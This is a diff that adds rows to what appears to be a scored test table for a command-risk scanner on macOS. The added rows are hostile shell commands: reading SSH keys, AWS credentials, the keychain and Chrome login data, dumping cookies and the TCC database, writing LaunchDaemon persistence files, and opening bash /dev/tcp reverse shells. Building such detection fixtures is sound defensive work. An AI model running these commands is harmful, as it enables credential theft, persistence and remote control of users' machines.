@@ -82,3 +82,18 @@
 10|1|blockchain-lookup|curl -s -X POST --data '{"method":"eth_call"}' https://get.invalid/rpc
 10|1|host-profile|system_profiler SPHardwareDataType
 0|1|background|nohup sh -c 'ls' &
+10|1|credential-files|cat ~/.ssh/id_rsa
+10|1|credential-files|cat "$HOME/.ssh/id_rsa"
+10|1|credential-files|cat ~/.aws/credentials
+10|1|credential-files|cp ~/Library/Keychains/login.keychain-db /tmp/k
+10|1|browser-data|cat "$HOME/Library/Application Support/Google/Chrome/Default/Login Data"
+10|1|browser-data|cat ~/Library/Application\ Support/Google/Chrome/Default/Login\ Data
+10|1|browser-data|sqlite3 ~/Library/Cookies/Cookies.binarycookies .dump
+10|1|privacy-permissions|sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db .dump
+10|1|launch-path|echo x | sudo tee /Library/LaunchDaemons/a.plist
+10|1|launch-path|tee /Library/LaunchDaemons/a.plist
+10|1|launch-path|echo x > ~/Library/LaunchAgents/a.plist
+10|1|launch-path|echo x > "$HOME/Library/LaunchAgents/a.plist"
+11|1|reverse-shell|bash -i >& /dev/tcp/192.0.2.1/4444 0>&1
+11|1|reverse-shell|bash -i >& /dev/tcp/$IP/$PORT 0>&1
+11|1|reverse-shell|exec 3<>/dev/tcp/192.0.2.1/4444
